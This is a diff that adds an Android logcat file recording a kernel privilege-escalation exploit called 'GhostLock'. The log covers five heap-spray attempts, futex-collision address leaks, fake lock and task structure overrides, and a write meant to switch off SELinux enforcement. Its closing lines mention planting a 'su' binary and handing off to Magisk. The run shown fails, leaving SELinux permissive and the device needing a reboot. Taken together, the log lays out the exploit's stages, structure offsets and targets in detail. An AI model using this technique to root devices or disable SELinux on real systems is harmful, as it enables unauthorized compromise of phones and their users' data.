@@ -1,0 +1,144 @@
+--------- beginning of main
+10-25 03:59:34.544  2822 14129 I GhostLock: GL| [-] task override: fake_task=ffffff804b8ea400 fake_task2=ffffff804b8ec800 (real owner-pool tasks)
+10-25 03:59:34.545  2822 14129 I GhostLock: GL| [-] task override: fake_task=ffffff804b8ea400 fake_task2=ffffff804b8ec800 (real owner-pool tasks)
+10-25 03:59:34.664  2822  5634 I GhostLock: GL| [*] [churn] 24 cpu-kwork-ji/s memfree=152408 kB memavail=763232 kB
+10-25 03:59:34.787  2822  5634 I GhostLock: GL| [*] [slab] whole prepare: mm 1024->992 (-32) slabs 64->62 (-2)
+10-25 03:59:34.788  2822  5634 I GhostLock: GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=0 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+10-25 03:59:34.789  2822  5634 I GhostLock: GL| [*] [spray] payload ready +3011ms
+10-25 03:59:35.149  2822  5634 I GhostLock: GL| [*] prepare_kernel_page ok attempt=1 +3410ms
+10-25 03:59:35.150  2822  5634 I GhostLock: GL| [*] [T+25963ms]   heap spray done
+10-25 03:59:35.151  2822  5634 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]: page=ffffff801451c000 pfn=5451c flags=0000000000008080 slab=1 buddy=0 chead=1 -> MISS(slab)
+10-25 03:59:35.152  2822  5634 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   window -4:0000 -3:0080 -2:0000 -1:0000 +0:8080 +1:0080 +2:0080 +3:0080 +4:8000 +5:0000 +6:0000 (block=4 pages; neighbours are compound heads too)
+10-25 03:59:35.152  2822  5634 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-25 03:59:35.153  2822  5634 I GhostLock: GL| [-] witness[W2: real_cred (fresh page)]: page ffffff801451c000 is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+10-25 03:59:35.154  2822  5634 I GhostLock: GL| [-] W2: real_cred (fresh page) attempt 1 route failed; backing off
+10-25 03:59:35.271  2822  5634 I GhostLock: GL| [*] W2: real_cred (fresh page) attempt 2/5
+10-25 03:59:35.272  2822 14129 I GhostLock: GL| [*] === W2: real_cred (fresh page) === target=0xffffff806618ab90 mode=2 leaf=0
+10-25 03:59:35.272  2822 14129 I GhostLock: GL| [*] [T+26115ms]   heap spray start
+10-25 03:59:35.391  2822  5634 I GhostLock: GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-25 03:59:35.996  2822  5634 I GhostLock: GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +700ms
+10-25 03:59:36.721  2822  5634 I GhostLock: GL| [*] [spray] finding futex collisions... +1377ms
+10-25 03:59:37.444  2822  5634 I GhostLock: GL| [*] [spray] early collision screen 15/7 at 31%
+10-25 03:59:38.171  2822  5634 I GhostLock: GL| [*] [spray] futex collisions found +2874ms
+10-25 03:59:38.172  2822  5634 I GhostLock: GL| [*] [spray] mm_struct leaked=0xffffff800a0fd000 +2899ms
+10-25 03:59:38.173  2822  5634 I GhostLock: GL| [*] [spray] leaked=ffffff800a0fd000 slab_base=ffffff800a0fc000 frag_order=2
+10-25 03:59:38.174  2822  5634 I GhostLock: GL| [-] lock override: fake_lock=ffffff800a0fd330 (= leaked mm + 0x330)
+10-25 03:59:38.175  2822  5634 I GhostLock: GL| [*] payload waiter@ffffff800a0fd180 compact=1 child=1 value=ffffff8002b7cab8 target=ffffff806618ab90
+10-25 03:59:38.176  2822  5634 I GhostLock: GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-25 03:59:38.177  2822  5634 I GhostLock: GL| [*]   pi_tree    = {pc=ffffff8002b7cab8 right=0 left=ffffff806618ab90} -> 0x...7c4 *(target)=value  [upstream shape]
+10-25 03:59:38.178  2822  5634 I GhostLock: GL| [*]   store bytes: b8 ca b7 (enforcing/checkreqprot/initialized)
+10-25 03:59:38.180  2822  5634 I GhostLock: GL| [-] task override: fake_task=ffffff804e41da00 fake_task2=ffffff804b8eda00 (real owner-pool tasks)
+10-25 03:59:38.181  2822  8416 I GhostLock: GL| [-] task override: fake_task=ffffff804e41da00 fake_task2=ffffff804b8eda00 (real owner-pool tasks)
+10-25 03:59:38.292  2822  5634 I GhostLock: GL| [*] [churn] 8 cpu-kwork-ji/s memfree=156268 kB memavail=761716 kB
+10-25 03:59:38.413  2822  5634 I GhostLock: GL| [*] [slab] whole prepare: mm 1056->1024 (-32) slabs 66->64 (-2)
+10-25 03:59:38.414  2822  5634 I GhostLock: GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=0 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+10-25 03:59:38.415  2822  5634 I GhostLock: GL| [*] [spray] payload ready +3056ms
+10-25 03:59:38.779  2822  5634 I GhostLock: GL| [*] prepare_kernel_page ok attempt=1 +3455ms
+10-25 03:59:38.780  2822  5634 I GhostLock: GL| [*] [T+29574ms]   heap spray done
+10-25 03:59:38.780  2822  5634 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]: page=ffffff800a0fc000 pfn=4a0fc flags=0000000000000400 slab=0 buddy=1 chead=0 -> MISS(buddy)
+10-25 03:59:38.781  2822  5634 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   window -4:0068 -3:0068 -2:0400 -1:0400 +0:0400 +1:0400 +2:0400 +3:0400 +4:0028 +5:0028 +6:0400 (block=4 pages; neighbours are compound heads too)
+10-25 03:59:38.781  2822  5634 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-25 03:59:38.782  2822  8562 I GhostLock: GL| [-] witness[W2: real_cred (fresh page)]: page ffffff800a0fc000 is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+10-25 03:59:38.782  2822  8562 I GhostLock: GL| [-] W2: real_cred (fresh page) attempt 2 route failed; backing off
+10-25 03:59:38.900  2822  5026 I GhostLock: GL| [*] W2: real_cred (fresh page) attempt 3/5
+10-25 03:59:38.900  2822  5026 I GhostLock: GL| [*] === W2: real_cred (fresh page) === target=0xffffff806618ab90 mode=2 leaf=0
+10-25 03:59:38.900  2822  5026 I GhostLock: GL| [*] [T+29706ms]   heap spray start
+10-25 03:59:38.901  2822  5026 I GhostLock: GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-25 03:59:39.623  2822 14129 I GhostLock: GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +694ms
+10-25 03:59:40.348  2822 14129 I GhostLock: GL| [*] [spray] finding futex collisions... +1415ms
+10-25 03:59:41.191  2822 14129 I GhostLock: GL| [*] [spray] early collision screen 16/7 at 31%
+10-25 03:59:41.917  2822 14129 I GhostLock: GL| [*] [spray] futex collisions found +2980ms
+10-25 03:59:41.918  2822 14129 I GhostLock: GL| [*] [spray] mm_struct leaked=0xffffff80622d8800 +3027ms
+10-25 03:59:41.919  2822 14129 I GhostLock: GL| [*] [spray] leaked=ffffff80622d8800 slab_base=ffffff80622d8000 frag_order=2
+10-25 03:59:41.920  2822 14129 I GhostLock: GL| [-] lock override: fake_lock=ffffff80622d8b30 (= leaked mm + 0x330)
+10-25 03:59:41.920  2822 14129 I GhostLock: GL| [*] payload waiter@ffffff80622d9180 compact=1 child=1 value=ffffff8002b7cab8 target=ffffff806618ab90
+10-25 03:59:41.921  2822 14129 I GhostLock: GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-25 03:59:41.922  2822 14129 I GhostLock: GL| [*]   pi_tree    = {pc=ffffff8002b7cab8 right=0 left=ffffff806618ab90} -> 0x...7c4 *(target)=value  [upstream shape]
+10-25 03:59:41.922  2822 14129 I GhostLock: GL| [*]   store bytes: b8 ca b7 (enforcing/checkreqprot/initialized)
+10-25 03:59:41.924  2822 14129 I GhostLock: GL| [-] task override: fake_task=ffffff804bb21200 fake_task2=ffffff804b8eb600 (real owner-pool tasks)
+10-25 03:59:41.924  2822 14129 I GhostLock: GL| [-] task override: fake_task=ffffff804bb21200 fake_task2=ffffff804b8eb600 (real owner-pool tasks)
+10-25 03:59:42.038  2822 14129 I GhostLock: GL| [*] [churn] 24 cpu-kwork-ji/s memfree=156924 kB memavail=762340 kB
+10-25 03:59:42.041  2822 14129 I GhostLock: GL| [*] [slab] whole prepare: mm 1072->1056 (-16) slabs 67->66 (-1)
+10-25 03:59:42.042  2822  2839 I GhostLock: GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=0 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+10-25 03:59:42.042  2822  2839 I GhostLock: GL| [*] [spray] payload ready +3195ms
+10-25 03:59:42.401  2822  5021 I GhostLock: GL| [*] prepare_kernel_page ok attempt=1 +3566ms
+10-25 03:59:42.402  2822  5021 I GhostLock: GL| [*] [T+33275ms]   heap spray done
+10-25 03:59:42.523  2822  5021 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]: page=ffffff80622d8000 pfn=a22d8 flags=0000000000000400 slab=0 buddy=1 chead=0 -> MISS(buddy)
+10-25 03:59:42.524  2822  5021 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   window -4:082c -3:086c -2:582c -1:086c +0:0400 +1:0400 +2:0400 +3:0400 +4:002c +5:086c +6:5828 (block=4 pages; neighbours are compound heads too)
+10-25 03:59:42.525  2822  2839 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-25 03:59:42.525  2822  2839 I GhostLock: GL| [-] witness[W2: real_cred (fresh page)]: page ffffff80622d8000 is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+10-25 03:59:42.526  2822  2839 I GhostLock: GL| [-] W2: real_cred (fresh page) attempt 3 route failed; backing off
+10-25 03:59:42.643  2822  5021 I GhostLock: GL| [*] W2: real_cred (fresh page) attempt 4/5
+10-25 03:59:42.644  2822  5021 I GhostLock: GL| [*] === W2: real_cred (fresh page) === target=0xffffff806618ab90 mode=2 leaf=0
+10-25 03:59:42.644  2822  5021 I GhostLock: GL| [*] [T+33405ms]   heap spray start
+10-25 03:59:42.645  2822  5021 I GhostLock: GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-25 03:59:43.249  2822  5021 I GhostLock: GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +706ms
+10-25 03:59:43.974  2822  5021 I GhostLock: GL| [*] [spray] finding futex collisions... +1391ms
+10-25 03:59:44.697  2822  5021 I GhostLock: GL| [*] [spray] early collision screen 16/7 at 31%
+10-25 03:59:45.422  2822  5021 I GhostLock: GL| [*] [spray] futex collisions found +2841ms
+10-25 03:59:45.423  2822  5021 I GhostLock: GL| [*] [spray] mm_struct leaked=0xffffff800a13bc00 +2869ms
+10-25 03:59:45.424  2822  5021 I GhostLock: GL| [*] [spray] leaked=ffffff800a13bc00 slab_base=ffffff800a138000 frag_order=2
+10-25 03:59:45.424  2822  5021 I GhostLock: GL| [-] lock override: fake_lock=ffffff800a13bf30 (= leaked mm + 0x330)
+10-25 03:59:45.425  2822  8416 I GhostLock: GL| [*] payload waiter@ffffff800a139180 compact=1 child=1 value=ffffff8002b7cab8 target=ffffff806618ab90
+10-25 03:59:45.426  2822  8416 I GhostLock: GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-25 03:59:45.426  2822  8416 I GhostLock: GL| [*]   pi_tree    = {pc=ffffff8002b7cab8 right=0 left=ffffff806618ab90} -> 0x...7c4 *(target)=value  [upstream shape]
+10-25 03:59:45.427  2822  8416 I GhostLock: GL| [*]   store bytes: b8 ca b7 (enforcing/checkreqprot/initialized)
+10-25 03:59:45.428  2822  8416 I GhostLock: GL| [-] task override: fake_task=ffffff8058a63600 fake_task2=ffffff804b8ea400 (real owner-pool tasks)
+10-25 03:59:45.429  2822  8416 I GhostLock: GL| [-] task override: fake_task=ffffff8058a63600 fake_task2=ffffff804b8ea400 (real owner-pool tasks)
+10-25 03:59:45.543  2822  8416 I GhostLock: GL| [*] [churn] 24 cpu-kwork-ji/s memfree=153796 kB memavail=759436 kB
+10-25 03:59:45.664  2822  8416 I GhostLock: GL| [*] [slab] whole prepare: mm 1072->1040 (-32) slabs 67->65 (-2)
+10-25 03:59:45.665  2822  8416 I GhostLock: GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=0 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+10-25 03:59:45.666  2822  8416 I GhostLock: GL| [*] [spray] payload ready +3028ms
+10-25 03:59:46.028  2822  8416 I GhostLock: GL| [*] prepare_kernel_page ok attempt=1 +3428ms
+10-25 03:59:46.029  2822  8416 I GhostLock: GL| [*] [T+36838ms]   heap spray done
+10-25 03:59:46.030  2822  8416 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]: page=ffffff800a138000 pfn=4a138 flags=0000000000000400 slab=0 buddy=1 chead=0 -> MISS(buddy)
+10-25 03:59:46.030  2822  8416 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   window -4:0400 -3:0400 -2:0028 -1:086c +0:0400 +1:0400 +2:0400 +3:0400 +4:0400 +5:0400 +6:0000 (block=4 pages; neighbours are compound heads too)
+10-25 03:59:46.032  2822  8416 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-25 03:59:46.033  2822  8416 I GhostLock: GL| [-] witness[W2: real_cred (fresh page)]: page ffffff800a138000 is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+10-25 03:59:46.034  2822  8416 I GhostLock: GL| [-] W2: real_cred (fresh page) attempt 4 route failed; backing off
+10-25 03:59:46.149  2822  8416 I GhostLock: GL| [*] W2: real_cred (fresh page) attempt 5/5
+10-25 03:59:46.149  2822  8416 I GhostLock: GL| [*] === W2: real_cred (fresh page) === target=0xffffff806618ab90 mode=2 leaf=0
+10-25 03:59:46.150  2822  8416 I GhostLock: GL| [*] [T+36969ms]   heap spray start
+10-25 03:59:46.150  2822  8416 I GhostLock: GL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-25 03:59:46.872  2822  8416 I GhostLock: GL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +702ms
+10-25 03:59:47.595  2822  8416 I GhostLock: GL| [*] [spray] finding futex collisions... +1428ms
+10-25 03:59:48.440  2822  8416 I GhostLock: GL| [*] [spray] early collision screen 16/7 at 31%
+10-25 03:59:49.162  2822  8416 I GhostLock: GL| [*] [spray] futex collisions found +2945ms
+10-25 03:59:49.162  2822  8416 I GhostLock: GL| [*] [spray] mm_struct leaked=0xffffff805e059400 +2986ms
+10-25 03:59:49.163  2822  8416 I GhostLock: GL| [*] [spray] leaked=ffffff805e059400 slab_base=ffffff805e058000 frag_order=2
+10-25 03:59:49.164  2822  8416 I GhostLock: GL| [-] lock override: fake_lock=ffffff805e059730 (= leaked mm + 0x330)
+10-25 03:59:49.164  2822  8416 I GhostLock: GL| [*] payload waiter@ffffff805e059180 compact=1 child=1 value=ffffff8002b7cab8 target=ffffff806618ab90
+10-25 03:59:49.165  2822  8416 I GhostLock: GL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-25 03:59:49.165  2822  8416 I GhostLock: GL| [*]   pi_tree    = {pc=ffffff8002b7cab8 right=0 left=ffffff806618ab90} -> 0x...7c4 *(target)=value  [upstream shape]
+10-25 03:59:49.166  2822  8416 I GhostLock: GL| [*]   store bytes: b8 ca b7 (enforcing/checkreqprot/initialized)
+10-25 03:59:49.166  2822  8416 I GhostLock: GL| [-] task override: fake_task=ffffff804b8ec800 fake_task2=ffffff804e41da00 (real owner-pool tasks)
+10-25 03:59:49.167  2822  8416 I GhostLock: GL| [-] task override: fake_task=ffffff804b8ec800 fake_task2=ffffff804e41da00 (real owner-pool tasks)
+10-25 03:59:49.283  2822  8416 I GhostLock: GL| [*] [churn] 82 cpu-kwork-ji/s memfree=152208 kB memavail=760812 kB
+10-25 03:59:49.284  2822  8416 I GhostLock: GL| [*] [slab] whole prepare: mm 1056->1024 (-32) slabs 66->64 (-2)
+10-25 03:59:49.284  2822  8416 I GhostLock: GL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=0 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+10-25 03:59:49.285  2822  8416 I GhostLock: GL| [*] [spray] payload ready +3141ms
+10-25 03:59:49.644  2822  8416 I GhostLock: GL| [*] prepare_kernel_page ok attempt=1 +3544ms
+10-25 03:59:49.645  2822  8416 I GhostLock: GL| [*] [T+40517ms]   heap spray done
+10-25 03:59:49.765  2822  8416 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]: page=ffffff805e058000 pfn=9e058 flags=0000000000000400 slab=0 buddy=1 chead=0 -> MISS(buddy)
+10-25 03:59:49.765  2822  8416 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   window -4:0868 -3:082c -2:0868 -1:582c +0:0400 +1:0400 +2:0400 +3:0400 +4:8080 +5:0080 +6:0080 (block=4 pages; neighbours are compound heads too)
+10-25 03:59:49.766  2822  8416 I GhostLock: GL| [*] witness[W2: real_cred (fresh page)]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+10-25 03:59:49.766  2822  8416 I GhostLock: GL| [-] witness[W2: real_cred (fresh page)]: page ffffff805e058000 is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+10-25 03:59:49.767  2822  8416 I GhostLock: GL| [-] W2: real_cred (fresh page) attempt 5 route failed; backing off
+10-25 03:59:49.886  2822  8416 I GhostLock: GL| [-] second shot (fresh page) routed=0 (verified=0)
+10-25 03:59:49.887  2822  8416 I GhostLock: GL| [*] W2 witness: beacon lead_uid=2000 lead_seccomp=0 -- NOT rooted
+10-25 04:00:04.880  2822  8416 I GhostLock: GL| [-] ORACLE child still running (no exit status)
+10-25 04:00:11.192  2822  8416 I GhostLock: GL| [-] cred pair never closed (cred=0 real=2000) -- refusing to commit credentials (that would BUG kernel/cred.c:459)
+10-25 04:00:14.230  2822  8416 I GhostLock: GL| [-] restore agent: 60 s timeout, still permissive -- restoring SELinux
+10-25 04:00:19.928  2822  8416 I GhostLock: GL| [-] SELinux restore through root FAILED (enforce=0 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
+10-25 04:00:29.382  2822  8416 I GhostLock: GL| [-] SELinux restore through root FAILED (enforce=0 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
+10-25 04:01:21.605  2822  8416 I GhostLock: GL| gl: file channel: no answer for nonce 1792872019.5300 (payload running?)
+10-25 04:01:26.599  2822  8416 I GhostLock: GL| [-] NO root channel reachable (file channel rc=5, socket unreachable); withdrawing /data/local/tmp/su and /data/local/tmp/glroot.info so no unusable `su` is left behind
+10-25 04:01:26.600  2822  8416 I GhostLock: GL| [+] no app seccomp filter (adb/shell flow); skipping W3
+10-25 04:01:28.554  2822  5021 I GhostLock: GL| [*] [T+139378ms] exploit complete
+10-25 04:01:28.924  2822  5021 I GhostLock: GL| <b> payload exited code=0
+10-25 04:01:28.937  2822  5225 I GhostLock: GL| <s> root window open -- summoning the Magisk session
+10-25 04:01:28.938  2822  5225 I GhostLock: GL| <s> magisk handoff ok=false home=-
+10-25 04:01:28.941  2822  5225 I GhostLock: GL| [m] no live root channel (payload listener not answering)
+10-25 04:01:28.946  2822  5225 I GhostLock: GL| <s> soft reboot requested by the setting (kernel root kept)
+10-25 04:01:28.946  2822  5225 I GhostLock: softReboot: accepted=false rc=null out=null
+10-25 04:01:28.947  2822  5225 I GhostLock: GL| <b> finished rc=0
